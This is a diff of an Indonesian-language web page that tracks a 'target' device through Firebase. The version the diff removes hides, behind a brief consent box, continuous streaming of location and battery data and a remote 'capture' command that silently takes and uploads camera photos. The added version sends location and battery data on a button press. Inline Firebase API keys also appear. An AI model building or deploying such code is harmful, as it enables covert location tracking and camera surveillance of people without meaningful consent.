@@ -2,133 +2,82 @@
 <html lang="id">
 <head>
 <meta charset="UTF-8">
+<title>Target Device</title>
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Mulai</title>
-
-<script type="module">
-  import { initializeApp } from "https://www.gstatic.com/firebasejs/12.7.0/firebase-app.js";
-  import { getDatabase, ref, set, onValue } from "https://www.gstatic.com/firebasejs/12.7.0/firebase-database.js";
-
-  const firebaseConfig = {
-    apiKey: "AIzaSyA691qpu9qb5FK6cPE8t-DjOfbjhlsRt4c",
-    authDomain: "testingtrackkamera.firebaseapp.com",
-    databaseURL: "https://testingtrackkamera-default-rtdb.asia-southeast1.firebasedatabase.app",
-    projectId: "testingtrackkamera",
-    storageBucket: "testingtrackkamera.appspot.com",
-    messagingSenderId: "503238719042",
-    appId: "1:503238719042:web:dd13190dbcb049b65bdfdb"
-  };
-
-  const app = initializeApp(firebaseConfig);
-  const db = getDatabase(app);
-  window.db=db; window.ref=ref; window.set=set; window.onValue=onValue;
-</script>
 
 <style>
-body{
-  margin:0;background:#020617;color:#e5e7eb;
-  font-family:sans-serif;display:flex;align-items:center;justify-content:center;height:100vh
+body {
+  background:#020617;
+  color:white;
+  font-family:Arial;
+  text-align:center;
+  padding:20px;
 }
-button{
-  padding:16px 28px;font-size:18px;border:none;border-radius:14px;
-  background:#38bdf8;color:#020617;font-weight:700
+button {
+  padding:15px 30px;
+  font-size:18px;
+  border:none;
+  border-radius:10px;
+  background:#22c55e;
 }
-#stop{display:none;background:#ef4444;color:#fff}
-#consent{
-  position:fixed;inset:0;background:rgba(0,0,0,.85);
-  display:none;align-items:center;justify-content:center
-}
-.box{
-  background:#020617;border:1px solid #38bdf8;border-radius:14px;
-  padding:22px;max-width:300px;text-align:center
+.card {
+  background:#0f172a;
+  padding:15px;
+  border-radius:10px;
+  margin-top:15px;
 }
 </style>
 </head>
-
 <body>
 
-<button id="start" onclick="openConsent()">▶ MULAI</button>
-<button id="stop" onclick="stopAll()">■ STOP</button>
+<h2>Target Device</h2>
+<button id="btn">Mulai Kirim</button>
 
-<video id="cam" autoplay playsinline style="display:none"></video>
+<div class="card" id="status">Status: idle</div>
 
-<div id="consent">
-  <div class="box">
-    <h3>Persetujuan Akses</h3>
-    <p>Website memerlukan izin kamera dan lokasi.</p>
-    <button onclick="agree()">OKE</button><br><br>
-    <a href="https://google.com" style="color:#38bdf8">Batal</a>
-  </div>
-</div>
+<script type="module">
+import { initializeApp } from "https://www.gstatic.com/firebasejs/12.7.0/firebase-app.js";
+import { getDatabase, ref, set } from "https://www.gstatic.com/firebasejs/12.7.0/firebase-database.js";
 
-<script>
-const TARGET_ID="target1";
-let stream=null, watchId=null;
+const firebaseConfig = {
+  apiKey: "AIzaSyA_iIgf0BBm-wMWS81hT6Eknw9NX2FMVCI",
+  authDomain: "testrackcamera.firebaseapp.com",
+  databaseURL: "https://testrackcamera-default-rtdb.asia-southeast1.firebasedatabase.app",
+  projectId: "testrackcamera",
+  storageBucket: "testrackcamera.firebasestorage.app",
+  messagingSenderId: "66573113204",
+  appId: "1:66573113204:web:55cdd8ce6812869a6d7e21"
+};
 
-// BATTERY
-let battery=null, charging=null;
-if(navigator.getBattery){
-  navigator.getBattery().then(b=>{
-    const u=()=>{battery=Math.round(b.level*100); charging=b.charging;}
-    u(); b.addEventListener("levelchange",u); b.addEventListener("chargingchange",u);
-  });
+const app = initializeApp(firebaseConfig);
+const db = getDatabase(app);
+
+// AUTO DEVICE ID
+let deviceId = localStorage.getItem("deviceId");
+if (!deviceId) {
+  deviceId = "device_" + Math.random().toString(36).slice(2, 8);
+  localStorage.setItem("deviceId", deviceId);
 }
 
-function openConsent(){ consent.style.display="flex"; }
+document.getElementById("btn").onclick = async () => {
+  status.innerText = "Mengambil data...";
 
-async function agree(){
-  try{
-    await navigator.mediaDevices.getUserMedia({video:{facingMode:{ideal:"environment"}}});
-    await new Promise((r,j)=>navigator.geolocation.getCurrentPosition(r,j));
-    consent.style.display="none";
-    startAll();
-  }catch(e){
-    alert("Izin kamera & lokasi wajib diaktifkan");
-  }
-}
+  navigator.geolocation.getCurrentPosition(async pos => {
+    const battery = await navigator.getBattery();
 
-function startAll(){
-  start.style.display="none";
-  stop.style.display="inline-block";
-
-  navigator.mediaDevices.getUserMedia({video:{facingMode:{ideal:"environment"}}})
-    .then(s=>{stream=s; cam.srcObject=s;});
-
-  watchId=navigator.geolocation.watchPosition(pos=>{
-    set(ref(db,"targets/"+TARGET_ID),{
-      latitude:pos.coords.latitude,
-      longitude:pos.coords.longitude,
-      accuracy:pos.coords.accuracy,
-      battery:battery,
-      charging:charging,
-      time:Date.now()
+    await set(ref(db, "tracking/" + deviceId), {
+      lat: pos.coords.latitude,
+      lng: pos.coords.longitude,
+      battery: Math.round(battery.level * 100),
+      lastUpdate: Date.now()
     });
+
+    status.innerText = "Data terkirim (" + deviceId + ")";
+  }, () => {
+    alert("Izin lokasi ditolak");
   });
-
-  onValue(ref(db,"targets/"+TARGET_ID+"/command"), snap=>{
-    if(!snap.exists()) return;
-    if(snap.val().action==="capture") capture();
-  });
-}
-
-function capture(){
-  if(!stream) return;
-  const c=document.createElement("canvas");
-  c.width=cam.videoWidth; c.height=cam.videoHeight;
-  c.getContext("2d").drawImage(cam,0,0);
-  const img=c.toDataURL("image/jpeg",0.85);
-
-  set(ref(db,"captures/"+TARGET_ID),{image:img,time:Date.now()});
-  set(ref(db,"targets/"+TARGET_ID+"/command"),null);
-}
-
-function stopAll(){
-  if(watchId) navigator.geolocation.clearWatch(watchId);
-  if(stream) stream.getTracks().forEach(t=>t.stop());
-  start.style.display="inline-block";
-  stop.style.display="none";
-}
+};
 </script>
 
 </body>
-</html>
+  </html>
